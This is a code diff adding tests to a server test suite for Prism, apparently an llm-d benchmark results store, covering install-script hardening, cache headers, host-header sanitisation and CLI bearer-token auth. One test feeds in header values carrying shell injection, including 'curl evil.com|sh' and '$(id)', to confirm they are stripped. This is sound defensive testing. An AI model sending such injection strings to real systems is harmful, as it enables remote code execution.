@@ -23,6 +23,11 @@ vi.mock('../../server/iam.ts', () => ({
 }));
 
 import { validateGitHubToken } from '../../server/oauth.ts';
+import {
+    mintPrismCliToken,
+    revokePrismCliToken,
+    clearRevokedCliTokensForTesting
+} from '../../server/cliAuth.ts';
 import { isPlaygroundMode } from '../../server/iam.ts';
 import * as gcsModule from '../../server/results/gcs.ts';
 import { resultsRouter } from '../../server/results/index.ts';
@@ -123,13 +128,16 @@ function createReqRes({
     host = 'prism.llm-d.ai',
     body = {},
     token = 'valid-token',
+    authorization,
     query = {},
     params = {}
 } = {}) {
     const headers = {
         host
     };
-    if (token !== undefined && token !== null) {
+    if (authorization !== undefined && authorization !== null) {
+        headers['authorization'] = authorization;
+    } else if (token !== undefined && token !== null) {
         headers['x-prism-github-token'] = token;
     }
 
@@ -423,6 +431,8 @@ describe('Agent-Native Results Store Backend & Schema (#185, #186)', () => {
         });
         expect(manRes.body.sha256.prismMjs).toMatch(/^[a-f0-9]{64}$/);
         expect(manRes.body.quickStart.zeroCloneCli).toContain('curl -fsSL https://prism.llm-d.ai/api/results/agent/prism.mjs');
+        expect(manRes.body.quickStart.zeroCloneCli).toContain('$HOME/.cache/prism/prism.mjs');
+        expect(manRes.body.quickStart.zeroCloneCli).not.toContain('/tmp/prism.mjs');
 
         // 2. GET /api/results/agent/SKILL.md injects Zero-Clone Remote Bootstrap callout
         const { req: skillReq, res: skillRes } = createReqRes({
@@ -433,8 +443,12 @@ describe('Agent-Native Results Store Backend & Schema (#185, #186)', () => {
 
         expect(skillRes.statusCode).toBe(200);
         expect(skillRes.getHeader('content-type')).toContain('text/markdown');
+        expect(skillRes.getHeader('cache-control')).toBe('private, max-age=300');
+        expect(skillRes.getHeader('vary')).toBe('Host');
         expect(skillRes.body).toContain('Zero-Clone Remote Bootstrap (Served by `https://custom-prism.example.com`)');
         expect(skillRes.body).toContain('https://custom-prism.example.com/api/results/agent/prism.mjs');
+        expect(skillRes.body).toContain('$HOME/.cache/prism/prism.mjs');
+        expect(skillRes.body).not.toContain('/tmp/prism.mjs');
 
         // 3. GET /api/results/agent/prism.mjs returns standalone CLI bundle with matching SHA-256 header
         const { req: cliReq, res: cliRes } = createReqRes({
@@ -467,9 +481,16 @@ describe('Agent-Native Results Store Backend & Schema (#185, #186)', () => {
 
         expect(shRes.statusCode).toBe(200);
         expect(shRes.getHeader('content-type')).toContain('text/x-shellscript');
+        expect(shRes.getHeader('cache-control')).toBe('private, max-age=300');
+        expect(shRes.getHeader('vary')).toBe('Host');
         expect(shRes.body).toContain('#!/usr/bin/env bash');
         expect(shRes.body).toContain(`EXPECTED_SHA256="${manRes.body.sha256.prismMjs}"`);
         expect(shRes.body).toContain('/api/results/agent/prism.mjs');
+        expect(shRes.body).toContain('chmod 700 "$SKILL_DIR" "$SKILL_DIR/scripts/prism.mjs"');
+        expect(shRes.body).toContain('openssl dgst -sha256');
+        expect(shRes.body).toContain('No SHA-256 verification tool found');
+        expect(shRes.body).toContain('rm -f "$SKILL_DIR/scripts/prism.mjs"');
+        expect(shRes.body).not.toContain('ACTUAL_SHA256="$EXPECTED_SHA256"');
 
         // 6. Verify Express resultsRouter registers /api/results/agent* and /SKILL.md BEFORE /api/results/:runId
         const routePaths = resultsRouter.stack
@@ -503,6 +524,8 @@ describe('Agent-Native Results Store Backend & Schema (#185, #186)', () => {
         getLlmsTxtHandler(llmsReq, llmsRes);
         expect(llmsRes.statusCode).toBe(200);
         expect(llmsRes.getHeader('content-type')).toContain('text/plain');
+        expect(llmsRes.getHeader('cache-control')).toBe('private, max-age=300');
+        expect(llmsRes.getHeader('vary')).toBe('Host');
         expect(llmsRes.body).toContain('# Prism — llm-d Benchmark Explorer & Results Store');
         expect(llmsRes.body).toContain('[Prism Results Store Agent Skill (SKILL.md)](https://prism.llm-d.ai/SKILL.md)');
         expect(llmsRes.body).toContain('[Agent Tooling Discovery Manifest](https://prism.llm-d.ai/api/results/agent)');
@@ -537,5 +560,192 @@ describe('Agent-Native Results Store Backend & Schema (#185, #186)', () => {
         expect(wkSkillMdRes.statusCode).toBe(200);
         expect(wkSkillMdRes.getHeader('content-type')).toContain('text/markdown');
         expect(wkSkillMdRes.body).toContain('Zero-Clone Remote Bootstrap (Served by `https://prism.llm-d.ai`)');
+    });
+
+    it('sanitizes malicious Host/X-Forwarded-Host headers and switches cache headers when PRISM_PUBLIC_URL is set', () => {
+        const prevPrismPublicUrl = globalThis.process.env.PRISM_PUBLIC_URL;
+        const prevPublicUrl = globalThis.process.env.PUBLIC_URL;
+        delete globalThis.process.env.PRISM_PUBLIC_URL;
+        delete globalThis.process.env.PUBLIC_URL;
+
+        try {
+            // 1. Malicious Host header falls back to https://prism.llm-d.ai (zero shell injection)
+            const { req: evilReq, res: evilShRes } = createReqRes({
+                url: '/api/results/agent/install.sh',
+                host: 'evil.com";curl evil.com|sh;#'
+            });
+            evilReq.headers['x-forwarded-host'] = 'attacker.example.com$(id)';
+            getAgentInstallScriptHandler(evilReq, evilShRes);
+
+            expect(evilShRes.statusCode).toBe(200);
+            expect(evilShRes.body).toContain('BASE_URL="${PRISM_API_URL:-https://prism.llm-d.ai}"');
+            expect(evilShRes.body).not.toContain('evil.com');
+            expect(evilShRes.body).not.toContain('attacker.example.com');
+            expect(evilShRes.getHeader('cache-control')).toBe('private, max-age=300');
+            expect(evilShRes.getHeader('vary')).toBe('Host');
+
+            // 2. Spoofed X-Forwarded-Host is ignored in favor of valid Host
+            const { req: xfhReq, res: xfhManRes } = createReqRes({
+                url: '/api/results/agent',
+                host: 'prism.internal.example.com'
+            });
+            xfhReq.headers['x-forwarded-host'] = 'evil.attacker.com';
+            getAgentToolingManifestHandler(xfhReq, xfhManRes);
+            expect(xfhManRes.body.baseUrl).toBe('https://prism.internal.example.com');
+
+            // 3. When PRISM_PUBLIC_URL is configured, dynamic docs use Cache-Control: public, max-age=300
+            globalThis.process.env.PRISM_PUBLIC_URL = 'https://canonical.prism.llm-d.ai/';
+            const { req: pubReq, res: pubSkillRes } = createReqRes({
+                url: '/api/results/agent/SKILL.md',
+                host: 'other-host.example.com'
+            });
+            getAgentSkillMdHandler(pubReq, pubSkillRes);
+            expect(pubSkillRes.statusCode).toBe(200);
+            expect(pubSkillRes.getHeader('cache-control')).toBe('public, max-age=300');
+            expect(pubSkillRes.getHeader('vary')).toBeUndefined();
+            expect(pubSkillRes.body).toContain('Served by `https://canonical.prism.llm-d.ai`');
+        } finally {
+            if (prevPrismPublicUrl === undefined) delete globalThis.process.env.PRISM_PUBLIC_URL;
+            else globalThis.process.env.PRISM_PUBLIC_URL = prevPrismPublicUrl;
+            if (prevPublicUrl === undefined) delete globalThis.process.env.PUBLIC_URL;
+            else globalThis.process.env.PUBLIC_URL = prevPublicUrl;
+        }
+    });
+
+    it('exposes auth discovery metadata in GET /api/results/agent while preserving endpoints keys', () => {
+        const prevClientId = globalThis.process.env.GITHUB_CLIENT_ID;
+        const prevDisabled = globalThis.process.env.PRISM_CLI_DEVICE_FLOW_ENABLED;
+        try {
+            globalThis.process.env.GITHUB_CLIENT_ID = 'Iv23liDiscoveryTest';
+            delete globalThis.process.env.PRISM_CLI_DEVICE_FLOW_ENABLED;
+
+            const { req, res } = createReqRes({
+                url: '/api/results/agent',
+                host: 'prism.llm-d.ai'
+            });
+            getAgentToolingManifestHandler(req, res);
+
+            expect(res.statusCode).toBe(200);
+            expect(res.body.endpoints).toEqual({
+                skillMd: 'https://prism.llm-d.ai/api/results/agent/SKILL.md',
+                cliBundle: 'https://prism.llm-d.ai/api/results/agent/prism.mjs',
+                exampleManifest: 'https://prism.llm-d.ai/api/results/agent/experiment.yaml',
+                installScript: 'https://prism.llm-d.ai/api/results/agent/install.sh'
+            });
+            expect(res.body.auth).toEqual({
+                method: 'github-device-flow',
+                deviceFlowEnabled: true,
+                githubClientId: 'Iv23liDiscoveryTest',
+                configEndpoint: 'https://prism.llm-d.ai/api/auth/cli/config',
+                exchangeEndpoint: 'https://prism.llm-d.ai/api/auth/cli/exchange',
+                meEndpoint: 'https://prism.llm-d.ai/api/auth/cli/me',
+                revokeEndpoint: 'https://prism.llm-d.ai/api/auth/cli/revoke'
+            });
+        } finally {
+            if (prevClientId === undefined) delete globalThis.process.env.GITHUB_CLIENT_ID;
+            else globalThis.process.env.GITHUB_CLIENT_ID = prevClientId;
+            if (prevDisabled === undefined) delete globalThis.process.env.PRISM_CLI_DEVICE_FLOW_ENABLED;
+            else globalThis.process.env.PRISM_CLI_DEVICE_FLOW_ENABLED = prevDisabled;
+        }
+    });
+
+    it('accepts Authorization: Bearer prism_cli_v1... tokens on submit, list, and get routes for user and admin roles', async () => {
+        const prevSecret = globalThis.process.env.PRISM_CLI_TOKEN_SECRET;
+        clearRevokedCliTokensForTesting();
+
+        try {
+            globalThis.process.env.PRISM_CLI_TOKEN_SECRET = 'test-backend-cli-secret';
+            vi.mocked(validateGitHubToken).mockClear();
+
+            const userMinted = mintPrismCliToken({
+                username: 'cli-contributor',
+                permission: 'user',
+                audience: 'https://prism.llm-d.ai'
+            });
+            const adminMinted = mintPrismCliToken({
+                username: 'cli-maintainer',
+                permission: 'admin',
+                audience: 'https://prism.llm-d.ai'
+            });
+
+            // 1. User CLI token can submit (pending review) without invoking validateGitHubToken
+            const { req: userSubReq, res: userSubRes } = createReqRes({
+                body: buildValidAgentPayload({ runLabel: 'CLI User Submission' }),
+                token: null,
+                authorization: `Bearer ${userMinted.token}`
+            });
+            await submitResultsHandler(userSubReq, userSubRes);
+            expect(userSubRes.statusCode).toBe(201);
+            expect(userSubRes.body.state).toBe('submitted_pending_review');
+            expect(validateGitHubToken).not.toHaveBeenCalled();
+
+            // 2. User CLI token is forbidden from direct-publishing to public (403)
+            const { req: userPubReq, res: userPubRes } = createReqRes({
+                body: buildValidAgentPayload({ runLabel: 'Forbidden Direct Public' }),
+                query: { targetState: 'public' },
+                token: null,
+                authorization: `Bearer ${userMinted.token}`
+            });
+            await submitResultsHandler(userPubReq, userPubRes);
+            expect(userPubRes.statusCode).toBe(403);
+
+            // 3. Admin CLI token can direct-publish to public (201)
+            const { req: adminSubReq, res: adminSubRes } = createReqRes({
+                body: buildValidAgentPayload({ runLabel: 'CLI Admin Direct Public' }),
+                query: { targetState: 'public' },
+                token: null,
+                authorization: `Bearer ${adminMinted.token}`
+            });
+            await submitResultsHandler(adminSubReq, adminSubRes);
+            expect(adminSubRes.statusCode).toBe(201);
+            expect(adminSubRes.body.state).toBe('public');
+
+            // 4. User CLI token can list own pending submission and get it by ID
+            const { req: listReq, res: listRes } = createReqRes({
+                query: { own: 'true' },
+                token: null,
+                authorization: `Bearer ${userMinted.token}`
+            });
+            await listResultsHandler(listReq, listRes);
+            expect(listRes.statusCode).toBe(200);
+            expect(listRes.body.items.map((item) => item.runId)).toEqual([userSubRes.body.runId]);
+
+            const { req: getReq, res: getRes } = createReqRes({
+                params: { runId: userSubRes.body.runId },
+                token: null,
+                authorization: `Bearer ${userMinted.token}`
+            });
+            await getResultsHandler(getReq, getRes);
+            expect(getRes.statusCode).toBe(200);
+            expect(getRes.body.github_author).toEqual({ username: 'cli-contributor' });
+
+            // 5. Revoked CLI token is rejected with 401 on submit
+            revokePrismCliToken(userMinted.token);
+            const { req: revokedReq, res: revokedRes } = createReqRes({
+                body: buildValidAgentPayload({ runLabel: 'Revoked Token Attempt' }),
+                token: null,
+                authorization: `Bearer ${userMinted.token}`
+            });
+            await submitResultsHandler(revokedReq, revokedRes);
+            expect(revokedRes.statusCode).toBe(401);
+            expect(validateGitHubToken).not.toHaveBeenCalled();
+
+            // 6. Legacy X-Prism-Github-Token continues to work via validateGitHubToken
+            vi.mocked(validateGitHubToken).mockResolvedValueOnce({
+                username: 'legacy-web-user',
+                permission: 'user'
+            });
+            const { req: legacyReq, res: legacyRes } = createReqRes({
+                body: buildValidAgentPayload({ runLabel: 'Legacy Web Submission' }),
+                token: 'ghu_legacy_web_token'
+            });
+            await submitResultsHandler(legacyReq, legacyRes);
+            expect(legacyRes.statusCode).toBe(201);
+            expect(validateGitHubToken).toHaveBeenCalledWith('ghu_legacy_web_token');
+        } finally {
+            clearRevokedCliTokensForTesting();
+            if (prevSecret === undefined) delete globalThis.process.env.PRISM_CLI_TOKEN_SECRET;
+            else globalThis.process.env.PRISM_CLI_TOKEN_SECRET = prevSecret;
+        }
     });
 });
